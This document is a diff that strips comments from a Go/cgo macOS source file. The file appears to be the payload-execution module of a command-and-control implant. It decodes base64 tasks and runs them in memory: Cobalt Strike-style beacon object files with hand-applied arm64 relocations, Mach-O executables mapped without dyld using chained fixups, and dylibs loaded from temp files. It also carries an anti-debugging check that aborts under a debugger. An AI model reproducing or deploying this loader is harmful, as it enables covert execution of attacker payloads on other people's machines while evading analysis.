@@ -30,18 +30,16 @@ static void *bof_dlsym(const char *name) {
 
 static void *bof_libc_fallback(const char *name);
 
-// dyld closures only bind referenced symbols; explicit handles over the
-// libSystem umbrella expose the full system symbol table for imports
 static void *libsys_handles[3] = {NULL, NULL, NULL};
 static const char *libsys_paths[3] = {
-	"/usr/lib/libSystem.B.dylib",          // umbrella: everything
-	"/usr/lib/system/libsystem_c.dylib",   // C runtime
-	"/usr/lib/system/libsystem_kernel.dylib" // syscalls (getppid etc.)
+	"/usr/lib/libSystem.B.dylib",
+	"/usr/lib/system/libsystem_c.dylib",
+	"/usr/lib/system/libsystem_kernel.dylib"
 };
 static void *sys_dlsym(const char *name) {
 	for (int i = 0; i < 3; i++) {
 		if (libsys_handles[i] == NULL) {
-			libsys_handles[i] = dlopen(libsys_paths[i], 1); // RTLD_LAZY
+			libsys_handles[i] = dlopen(libsys_paths[i], 1);
 		}
 		if (libsys_handles[i] != NULL) {
 			void *p = dlsym(libsys_handles[i], name);
@@ -50,8 +48,6 @@ static void *sys_dlsym(const char *name) {
 	}
 	return NULL;
 }
-// dlsym wants names WITHOUT the C leading underscore; the static
-// fallback table is keyed WITH it. Accept either, try both.
 static void *resolve_symbol(const char *name) {
 	void *p = dlsym(RTLD_DEFAULT, name);
 	if (p == NULL && name[0] == '_') p = sys_dlsym(name + 1);
@@ -60,9 +56,6 @@ static void *resolve_symbol(const char *name) {
 	return p;
 }
 
-// ---- BOF output API ------------------------------------------------------
-// buffers are registered from Go (package-level arrays do not move), so
-// no C globals are referenced across the boundary
 static unsigned char *bof_out_dst = NULL;
 static unsigned long  bof_out_len = 0, bof_out_cap = 0;
 static void bof_set_out(unsigned char *dst, unsigned long cap) {
@@ -77,8 +70,6 @@ static void bof_output_impl(const char *s) {
 }
 static void *bof_output_ptr(void) { return (void *)&bof_output_impl; }
 
-// dyld closures only bind referenced symbols; this force-binds common
-// libc functions for object-file externs.
 #pragma clang diagnostic ignored "-Wdeprecated-declarations"
 static unsigned long bof_stack_guard_value = 0x52616e676f6f6e21;
 static void bof_stack_fail(void) { abort(); }
@@ -118,11 +109,9 @@ static void *bof_libc_fallback(const char *name) {
 	return NULL;
 }
 
-// ---- Apple Silicon W^X -----------------------------------------------------
 static void bof_jit_writable(void)   { pthread_jit_write_protect_np(0); }
 static void bof_jit_executable(void) { pthread_jit_write_protect_np(1); }
 
-// ---- MH_EXECUTE stdout capture ---------------------------------------------
 static unsigned char *exec_out_dst = NULL;
 static unsigned long  exec_out_cap = 0, exec_out_len = 0;
 static void exec_set_out(unsigned char *dst, unsigned long cap) {
@@ -146,8 +135,6 @@ static int exec_capture_start(void) {
 
 static void exec_capture_stop(void) {
 	fflush(stdout);
-	// restore the real fds FIRST: the dup'd descriptors hold the pipe
-	// write end open, and read() below would block forever on EOF
 	if (saved_stdout >= 0) {
 		dup2(saved_stdout, STDOUT_FILENO);
 		close(saved_stdout);
@@ -172,11 +159,10 @@ static int call_main(void *fn) {
 }
 
 static void *dlopen_path(const char *path) {
-	return dlopen(path, 0x102); // RTLD_NOW | RTLD_GLOBAL
+	return dlopen(path, 0x102);
 }
 static char *dl_err(void) { return dlerror(); }
 
-// ---- debugger check ----------------------------------------------------------
 #include <sys/sysctl.h>
 static int check_debugger(void) {
 	int mib[4] = {CTL_KERN, KERN_PROC, KERN_PROC_PID, getpid()};
@@ -206,17 +192,17 @@ import (
 	"golang.org/x/sys/unix"
 )
 
-// ------------------------------------------------------------------ */
-/* public API (dispatched from tasks.go)                              */
-/* ------------------------------------------------------------------ */
 
-var machoRunMu sync.Mutex // serialize native execution + output buffers
 
-// package-level arrays: stable addresses, registered into C per run
+
+
+var machoRunMu sync.Mutex
+
+
 var bofOutBuf [131072]byte
 var execOutBuf [131072]byte
 
-// segmentsOf returns LC_SEGMENT_64 entries in load-command order.
+
 func segmentsOf(f *macho.File) []*macho.Segment {
 	var out []*macho.Segment
 	for _, l := range f.Loads {
@@ -227,7 +213,7 @@ func segmentsOf(f *macho.File) []*macho.Segment {
 	return out
 }
 
-// runMachOModule loads and executes a Mach-O image from base64.
+
 func runMachOModule(binaryB64 string, _ []string) (string, error) {
 	if C.check_debugger() == 1 {
 		return "", fmt.Errorf("macho: debugger detected")
@@ -250,7 +236,7 @@ func runMachOModule(binaryB64 string, _ []string) (string, error) {
 	}
 }
 
-// loadAndRunBOF is the CS-style object entry: go(args, argsLen).
+
 func loadAndRunBOF(objB64, argsB64 string) (string, error) {
 	obj, err := base64.StdEncoding.DecodeString(objB64)
 	if err != nil {
@@ -265,8 +251,8 @@ func loadAndRunBOF(objB64, argsB64 string) (string, error) {
 	return executeMachOObject(obj, args)
 }
 
-// runDylibModule loads a dylib via dlopen from a temp file (constructors
-// run). v1: disk-backed; in-memory dylib loading is future work.
+
+
 func runDylibModule(dylibB64 string) (string, error) {
 	data, err := base64.StdEncoding.DecodeString(dylibB64)
 	if err != nil {
@@ -281,7 +267,7 @@ func runDylibModule(dylibB64 string) (string, error) {
 	cn := C.CString(tmp)
 	defer C.free(unsafe.Pointer(cn))
 	var h unsafe.Pointer
-	// capture constructor stdout/stderr around dlopen
+
 	machoRunMu.Lock()
 	runtime.LockOSThread()
 	C.exec_set_out((*C.uchar)(unsafe.Pointer(&execOutBuf[0])), C.ulong(len(execOutBuf)))
@@ -303,7 +289,7 @@ func runDylibModule(dylibB64 string) (string, error) {
 	return "dylib loaded:\n" + out, nil
 }
 
-// runPayload auto-detects and runs any payload type.
+
 func runPayload(payloadB64 string, payloadType string) (string, error) {
 	data, err := base64.StdEncoding.DecodeString(payloadB64)
 	if err != nil {
@@ -338,13 +324,13 @@ func runPayload(payloadB64 string, payloadType string) (string, error) {
 	}
 }
 
-// ------------------------------------------------------------------ */
-/* MH_OBJECT loader (BOF: relocations + injected API + output)         */
-/* ------------------------------------------------------------------ */
+
+
+
 
 func executeMachOObject(obj []byte, args []byte) (string, error) {
 	if len(args) > 0 && args[len(args)-1] != 0 {
-		args = append(args, 0) // NUL-terminate for C string consumers
+		args = append(args, 0)
 	}
 	f, err := macho.NewFile(bytes.NewReader(obj))
 	if err != nil {
@@ -362,9 +348,9 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 	runtime.LockOSThread()
 	defer runtime.UnlockOSThread()
 
-	// section layout mirrors the object's own packed image: each section
-	// sits at its file-offset delta from the first section. Symbol
-	// n_values are offsets in this same image, so they resolve verbatim.
+
+
+
 	type placed struct{ base uint64 }
 	sects := make([]placed, len(f.Sections))
 	firstOff := f.Sections[0].Offset
@@ -417,19 +403,19 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 		}
 	}
 
-	// symbols: defined (external AND local) + resolved externs;
-	// sym.Value is an offset within its section
+
+
 	const nExt = 0x01
 	symAddr := make(map[uint32]uint64)
 	for i, sym := range f.Symtab.Syms {
 		if sym.Sect != 0 {
 			if int(sym.Sect) >= 1 && int(sym.Sect) <= len(sects) {
-				symAddr[uint32(i)] = base + sym.Value // RUNTIME address
+				symAddr[uint32(i)] = base + sym.Value
 			}
 			continue
 		}
 		if sym.Type&nExt == 0 {
-			continue // debug/stab entries
+			continue
 		}
 		if sym.Name == "bof_output" || sym.Name == "_bof_output" {
 			symAddr[uint32(i)] = uint64(uintptr(C.bof_output_ptr()))
@@ -444,7 +430,7 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 		symAddr[uint32(i)] = uint64(uintptr(p))
 	}
 
-	// trampolines: 16-byte absolute-jump stubs for out-of-range BRANCH26
+
 	trampNext := (total + 15) &^ 15
 	trampFor := make(map[uint64]uint64)
 	makeTramp := func(target uint64) uint64 {
@@ -455,15 +441,15 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 		if t+16 > uint64(len(mem)) {
 			return 0
 		}
-		binary.LittleEndian.PutUint32(mem[t:], 0x58000050)   // ldr x16, #8
-		binary.LittleEndian.PutUint32(mem[t+4:], 0xD61F0200) // br x16
+		binary.LittleEndian.PutUint32(mem[t:], 0x58000050)
+		binary.LittleEndian.PutUint32(mem[t+4:], 0xD61F0200)
 		binary.LittleEndian.PutUint64(mem[t+8:], target)
 		trampNext += 16
 		trampFor[target] = t
 		return t
 	}
 
-	// arm64 relocations
+
 	for si, s := range f.Sections {
 		sbase := sects[si].base
 		for _, r := range s.Relocs {
@@ -478,7 +464,7 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 				if idx < 0 || idx >= len(sects) {
 					return 0, fmt.Errorf("reloc: bad section %d", r.Value)
 				}
-				return base + sects[idx].base, nil // RUNTIME address
+				return base + sects[idx].base, nil
 			}
 			off := sbase + uint64(r.Addr)
 			if off+8 > uint64(len(mem)) {
@@ -490,7 +476,7 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 					si, r.Type, r.Extern, r.Value, off, tv, binary.LittleEndian.Uint32(mem[off:]))
 			}
 			switch r.Type {
-			case 0: // UNSIGNED
+			case 0:
 				t, terr := target()
 				if terr != nil {
 					return "", terr
@@ -502,7 +488,7 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 				} else {
 					return "", fmt.Errorf("UNSIGNED len %d", r.Len)
 				}
-			case 2: // BRANCH26
+			case 2:
 				t, terr := target()
 				if terr != nil {
 					return "", terr
@@ -518,7 +504,7 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 					delta = int64(t-(base+off)) >> 2
 				}
 				binary.LittleEndian.PutUint32(mem[off:], (instr&^0x03FF_FFFF)|uint32(delta)&0x03FF_FFFF)
-			case 3, 5: // PAGE21 / GOT_LOAD_PAGE21 (both patch adrp to the symbol page)
+			case 3, 5:
 				t, terr := target()
 				if terr != nil {
 					return "", terr
@@ -527,28 +513,28 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 				imm := int64((t&^0xFFF)-((base+off)&^0xFFF)) >> 12
 				binary.LittleEndian.PutUint32(mem[off:],
 					(instr&^(0x3<<29|0x7FFFF<<5))|(uint32(imm&3)<<29)|(uint32((imm>>2)&0x7FFFF)<<5))
-			case 4: // PAGEOFF12: add/ldr forming the address directly
+			case 4:
 				t, terr := target()
 				if terr != nil {
 					return "", terr
 				}
 				instr := binary.LittleEndian.Uint32(mem[off:])
 				shift := uint32(0)
-				if (instr>>24)&0x3B == 0x39 || (instr>>24)&0x3B == 0x3D { // LDR/STR unsigned imm: scale by access size
+				if (instr>>24)&0x3B == 0x39 || (instr>>24)&0x3B == 0x3D {
 					shift = (instr >> 30) & 3
 				}
-				// ADD-immediate imm12 is unshifted
+
 				binary.LittleEndian.PutUint32(mem[off:], (instr&^0xFFF000)|((uint32(t&0xFFF)>>shift)<<10))
-			case 6: // GOT_LOAD_PAGEOFF12: pair is `ldr xN,[xN,#imm]` loading
-				// through a GOT slot; rewrite the LDR into an ADD that
-				// forms the symbol address directly (Rn/Rt/imm12 field
-				// positions are identical between the two encodings)
+			case 6:
+
+
+
 				t, terr := target()
 				if terr != nil {
 					return "", terr
 				}
 				instr := binary.LittleEndian.Uint32(mem[off:])
-				instr = (instr & 0x3FFFFF) | 0x91000000 // LDR -> ADD
+				instr = (instr & 0x3FFFFF) | 0x91000000
 				instr = (instr &^ 0xFFF000) | ((uint32(t & 0xFFF)) << 10)
 				binary.LittleEndian.PutUint32(mem[off:], instr)
 			default:
@@ -557,7 +543,7 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 		}
 	}
 
-	// entry `_go` - its address may legitimately be 0, so use map presence
+
 	var entryOff uint64
 	hasEntry := false
 	for i, sym := range f.Symtab.Syms {
@@ -597,20 +583,20 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 		argPtr = &args[0]
 		argLen = uint64(len(args))
 	}
-	// also capture printf-style output (fd 1/2) around the call
+
 	C.exec_set_out((*C.uchar)(unsafe.Pointer(&execOutBuf[0])), C.ulong(len(execOutBuf)))
 	if cr := C.exec_capture_start(); cr == 0 {
 		rc := C.bof_call_entry(unsafe.Pointer(&mem[entryOff]),
 			(*C.uchar)(unsafe.Pointer(argPtr)), C.ulong(argLen))
 		C.exec_capture_stop()
-		_ = rc // void entries leave garbage in x0
+		_ = rc
 	} else {
 		C.bof_call_entry(unsafe.Pointer(&mem[entryOff]),
 			(*C.uchar)(unsafe.Pointer(argPtr)), C.ulong(argLen))
 	}
-	out := string(bofOutBuf[:C.bof_get_len()]) // bof_output() API
+	out := string(bofOutBuf[:C.bof_get_len()])
 	if printfOut := string(execOutBuf[:C.exec_get_len()]); printfOut != "" {
-		out += printfOut // printf/fd output
+		out += printfOut
 	}
 	if out == "" {
 		out = "(no output)"
@@ -618,18 +604,18 @@ func executeMachOObject(obj []byte, args []byte) (string, error) {
 	return out, nil
 }
 
-// ------------------------------------------------------------------ */
-/* MH_EXECUTE in-memory loader (chained fixups + LC_MAIN)             */
-/* ------------------------------------------------------------------ */
 
-// raw load command IDs
+
+
+
+
 const (
 	lcMain              = 0x80000028
 	lcDyldChainedFixups = 0x80000034
 )
 
-// executeMachOExecutableInMemory maps a MH_EXECUTE image without dyld,
-// applies chained fixups, and calls LC_MAIN with stdout captured.
+
+
 func executeMachOExecutableInMemory(data []byte) (string, error) {
 	f, err := macho.NewFile(bytes.NewReader(data))
 	if err != nil {
@@ -644,7 +630,7 @@ func executeMachOExecutableInMemory(data []byte) (string, error) {
 	runtime.LockOSThread()
 	defer runtime.UnlockOSThread()
 
-	// image extent over non-PAGEZERO segments; image is laid out from 0
+
 	segs := segmentsOf(f)
 	minVM := uint64(1) << 62
 	maxVM := uint64(0)
@@ -675,7 +661,7 @@ func executeMachOExecutableInMemory(data []byte) (string, error) {
 	base := uint64(uintptr(unsafe.Pointer(&mem[0])))
 	moff := func(vmaddr uint64) uint64 { return vmaddr - slide }
 
-	// copy segment file data
+
 	for _, s := range segs {
 		if s.Filesz == 0 {
 			continue
@@ -686,20 +672,20 @@ func executeMachOExecutableInMemory(data []byte) (string, error) {
 		copy(mem[moff(s.Addr):], data[s.Offset:s.Offset+s.Filesz])
 	}
 
-	// chained fixups (rebase + bind)
+
 	if err := applyChainedFixups(f, data, mem, slide, base); err != nil {
 		return "", err
 	}
 
-	// entry from LC_MAIN (entryoff is __TEXT-relative file offset)
+
 	entryOff, err := findMainEntryOffset(data)
 	if err != nil {
 		return "", err
 	}
 
-	// flip executable segments to RX now that fixups are applied
+
 	for _, s := range segs {
-		if s.Prot&0x4 == 0 { // VM_PROT_EXECUTE
+		if s.Prot&0x4 == 0 {
 			continue
 		}
 		off := moff(s.Addr)
@@ -709,8 +695,8 @@ func executeMachOExecutableInMemory(data []byte) (string, error) {
 		}
 	}
 
-	// run with stdout/stderr captured (RG_DBG=1 leaves fds untouched
-	// so a crash trace is visible while debugging)
+
+
 	if os.Getenv("RG_DBG") == "" {
 		C.exec_set_out((*C.uchar)(unsafe.Pointer(&execOutBuf[0])), C.ulong(len(execOutBuf)))
 		if rc := C.exec_capture_start(); rc != 0 {
@@ -729,7 +715,7 @@ func executeMachOExecutableInMemory(data []byte) (string, error) {
 	return fmt.Sprintf("main returned %d\n%s", int32(rc), out), nil
 }
 
-// findMainEntryOffset scans raw load commands for LC_MAIN.
+
 func findMainEntryOffset(data []byte) (uint64, error) {
 	if len(data) < 32 {
 		return 0, fmt.Errorf("macho exec: short file")
@@ -747,21 +733,21 @@ func findMainEntryOffset(data []byte) (uint64, error) {
 			if int(off)+16 > len(data) {
 				return 0, fmt.Errorf("macho exec: LC_MAIN truncated")
 			}
-			return le.Uint64(data[off+8 : off+16]), nil // entryoff
+			return le.Uint64(data[off+8 : off+16]), nil
 		}
 		off += size
 	}
 	return 0, fmt.Errorf("macho exec: no LC_MAIN")
 }
 
-// chained-fixups import formats (mach-o/fixup-chains.h)
+
 const (
-	dyldChainImport       = 1 // dyld_chained_import, 4 bytes
-	dyldChainImportAddend = 2 // dyld_chained_import_addend, 8 bytes
+	dyldChainImport       = 1
+	dyldChainImportAddend = 2
 )
 
-// applyChainedFixups parses LC_DYLD_CHAINED_FIXUPS v0 and applies
-// DYLD_CHAINED_PTR_64 rebases and binds across the image.
+
+
 func applyChainedFixups(f *macho.File, data, mem []byte, slide, base uint64) error {
 	blob, err := findChainedFixupsBlob(data)
 	if err != nil {
@@ -778,7 +764,7 @@ func applyChainedFixups(f *macho.File, data, mem []byte, slide, base uint64) err
 	importsCount := le.Uint32(blob[16:20])
 	importsFormat := le.Uint32(blob[20:24])
 
-	// imports: lib_ordinal:8 | weak_import:1 | name_offset:23
+
 	type imp struct {
 		name   string
 		addend int64
@@ -797,7 +783,7 @@ func applyChainedFixups(f *macho.File, data, mem []byte, slide, base uint64) err
 		default:
 			return fmt.Errorf("chained fixups: imports format %d unsupported", importsFormat)
 		}
-		nameOff := v >> 9 // bits 9..31: 23-bit offset into the symbol pool
+		nameOff := v >> 9
 		if int(nameOff) < len(symPool) {
 			if end := bytes.IndexByte(symPool[nameOff:], 0); end > 0 {
 				imports[i].name = string(symPool[nameOff : nameOff+uint32(end)])
@@ -806,7 +792,7 @@ func applyChainedFixups(f *macho.File, data, mem []byte, slide, base uint64) err
 		imports[i].addend = addend
 	}
 
-	// resolve import addresses once
+
 	importAddr := make([]uint64, len(imports))
 	for i, im := range imports {
 		if im.name == "" {
@@ -825,7 +811,7 @@ func applyChainedFixups(f *macho.File, data, mem []byte, slide, base uint64) err
 		importAddr[i] = uint64(uintptr(p)) + uint64(im.addend)
 	}
 
-	// dyld_chained_starts_in_image: seg_count + seg_info_offset[]
+
 	segCount := le.Uint32(blob[startsOffset:])
 	segs := segmentsOf(f)
 	for segIdx, s := range segs {
@@ -834,14 +820,14 @@ func applyChainedFixups(f *macho.File, data, mem []byte, slide, base uint64) err
 		}
 		info := le.Uint32(blob[startsOffset+4+uint32(segIdx)*4:])
 		if info == 0 {
-			continue // no fixups in this segment
+			continue
 		}
 		ss := blob[startsOffset+info:]
 
-		// dyld_chained_starts_in_segment (SDK fixup-chains.h):
-		//   u32 size | u16 page_size (raw 0x1000/0x4000) | u16 pointer_format
-		//   u64 segment_offset | u32 max_valid_pointer | u16 page_count
-		//   u16 page_start[]
+
+
+
+
 		pageSize := uint64(le.Uint16(ss[4:6]))
 		pointerFormat := le.Uint16(ss[6:8])
 		if os.Getenv("RG_DBG") != "" {
@@ -849,9 +835,9 @@ func applyChainedFixups(f *macho.File, data, mem []byte, slide, base uint64) err
 				s.Name, info, pageSize, pointerFormat, le.Uint16(ss[20:22]), ss[20:24])
 		}
 		pageCount := le.Uint16(ss[20:22])
-		// format 2 (PTR_64, target=vmaddr) and 6 (PTR_64_OFFSET, target=
-		// runtime offset) share the same 64-bit entry layout; our rebase
-		// path already treats the target as an offset from image start
+
+
+
 		if pointerFormat != 2 && pointerFormat != 6 {
 			return fmt.Errorf("chained fixups: pointer format %d unsupported", pointerFormat)
 		}
@@ -859,9 +845,9 @@ func applyChainedFixups(f *macho.File, data, mem []byte, slide, base uint64) err
 		for p := uint32(0); p < uint32(pageCount); p++ {
 			start := le.Uint16(ss[22+p*2:])
 			if start == 0xFFFF {
-				continue // DYLD_CHAINED_PTR_START_NONE
+				continue
 			}
-			// start == 0 is VALID: the chain begins at page offset 0
+
 			pageVM := s.Addr + uint64(p)*pageSize
 			off := uint64(start)
 			for {
@@ -875,7 +861,7 @@ func applyChainedFixups(f *macho.File, data, mem []byte, slide, base uint64) err
 					fmt.Fprintf(os.Stderr, "DBG chain loc=+0x%x entry=0x%016x next=%d seg=%s p=%d off=0x%x\n",
 						loc, entry, next, s.Name, p, off)
 				}
-				if entry&(1<<63) != 0 { // bind
+				if entry&(1<<63) != 0 {
 					ord := entry & 0xFFFFFF
 					add := int64((entry >> 24) & 0xFF)
 					if add >= 128 {
@@ -884,12 +870,12 @@ func applyChainedFixups(f *macho.File, data, mem []byte, slide, base uint64) err
 					if ord < uint64(len(importAddr)) {
 						le.PutUint64(mem[loc:], importAddr[ord]+uint64(add))
 					}
-				} else { // rebase: target is an offset from image start
+				} else {
 					target := entry & 0xFFFFFFFFF
 					le.PutUint64(mem[loc:], base+target)
 				}
 				if next == 0 || off+next*4+8 > pageSize {
-					break // chains stay within a page
+					break
 				}
 				off += next * 4
 			}
@@ -898,7 +884,7 @@ func applyChainedFixups(f *macho.File, data, mem []byte, slide, base uint64) err
 	return nil
 }
 
-// findChainedFixupsBlob locates the LC_DYLD_CHAINED_FIXUPS payload.
+
 func findChainedFixupsBlob(data []byte) ([]byte, error) {
 	if len(data) < 32 {
 		return nil, fmt.Errorf("short file")
@@ -931,21 +917,21 @@ func findChainedFixupsBlob(data []byte) ([]byte, error) {
 	return nil, fmt.Errorf("no LC_DYLD_CHAINED_FIXUPS (v1 requires -Wl,-fixup_chains, the modern default)")
 }
 
-// ------------------------------------------------------------------ */
-/* exported hooks for the macho_script local test harness             */
-/* ------------------------------------------------------------------ */
 
-// ExecuteMachOObjectBytes runs a Mach-O object (BOF) from raw bytes.
+
+
+
+
 func ExecuteMachOObjectBytes(obj, args []byte) (string, error) {
 	return executeMachOObject(obj, args)
 }
 
-// ExecuteMachOExecutableBytes runs a MH_EXECUTE image fully in memory.
+
 func ExecuteMachOExecutableBytes(data []byte) (string, error) {
 	return executeMachOExecutableInMemory(data)
 }
 
-// LoadDylibBytes loads a dylib (temp file + dlopen, v1).
+
 func LoadDylibBytes(data []byte) (string, error) {
 	return runDylibModule(base64.StdEncoding.EncodeToString(data))
 }
